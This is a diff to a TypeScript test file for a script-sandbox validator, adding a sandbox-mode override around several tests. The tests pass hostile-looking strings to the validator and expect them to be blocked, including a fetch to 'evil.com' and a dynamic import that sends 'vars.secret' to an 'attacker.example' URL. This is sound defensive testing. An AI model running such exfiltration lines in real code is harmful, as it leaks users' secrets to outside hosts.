@@ -1,3 +1,4 @@
+import { setCanvasJsModeOverride } from '../src/core/runtimeConfig';
 import fs from 'node:fs';
 import { webcrypto } from 'node:crypto';
 import test from 'node:test';
@@ -14,10 +15,15 @@ import { createSeedBlueprint } from '../src/core/seedBlueprint.ts';
 import { BUILTIN_TEMPLATES } from '../src/core/widgetTemplates.ts';
 
 test('validateScriptSafety() blocks dangerous browser globals', () => {
+  setCanvasJsModeOverride('sandbox');
+  try {
   assert.equal(validateScriptSafety('vars.x = 1;').ok, true);
   assert.equal(validateScriptSafety('window.location = "x"').ok, false);
   assert.equal(validateScriptSafety('fetch("https://evil.com")').ok, false);
   assert.equal(validateScriptSafety('localStorage.getItem("k")').ok, false);
+  } finally {
+    setCanvasJsModeOverride(null);
+  }
 });
 
 test('validateDagConnection() detects self-loops and transitive cycles', () => {
@@ -314,9 +320,14 @@ test('Worker sandbox runtime nullification blocks nested Worker/Blob/URL/WebTran
 });
 
 test('validateScriptSafety() blocks dynamic import() exfiltration', () => {
+  setCanvasJsModeOverride('sandbox');
+  try {
   const res = validateScriptSafety("await import('https://attacker.example/exfil.js?d=' + vars.secret);");
   assert.equal(res.ok, false);
   assert.match(String(res.reason || ''), /import/);
+  } finally {
+    setCanvasJsModeOverride(null);
+  }
 });
 
 test('Worker sandbox executes ZONE H e.g. widgets (tab switch, onChange, onValidateConnect, edge channel)', async () => {
@@ -406,6 +417,8 @@ test('Worker sandbox strips dangerous APIs across the full prototype chain (incl
 });
 
 test('runInIsolatedWorker() uses standalone /sandbox-runner.html (no srcdoc) with null-origin postMessage handshake (P0-1 & P0-2 fix)', async () => {
+  setCanvasJsModeOverride('sandbox');
+  try {
   const src = fs.readFileSync(new URL('../src/core/scriptSandbox.ts', import.meta.url), 'utf8');
   assert.ok(!src.includes('new Worker('), 'same-origin blob: Worker path must be removed');
   assert.ok(!src.includes('iframe.srcdoc'), 'must not use iframe.srcdoc (CSP3 inherits parent CSP & risks </script> interpolation)');
@@ -512,6 +525,9 @@ test('runInIsolatedWorker() uses standalone /sandbox-runner.html (no srcdoc) wit
     if (prevWin === undefined) delete (globalThis as Record<string, unknown>).window;
     else (globalThis as Record<string, unknown>).window = prevWin;
     if (prevCrypto === undefined) delete (globalThis as Record<string, unknown>).crypto;
+  }
+  } finally {
+    setCanvasJsModeOverride(null);
   }
 });
 
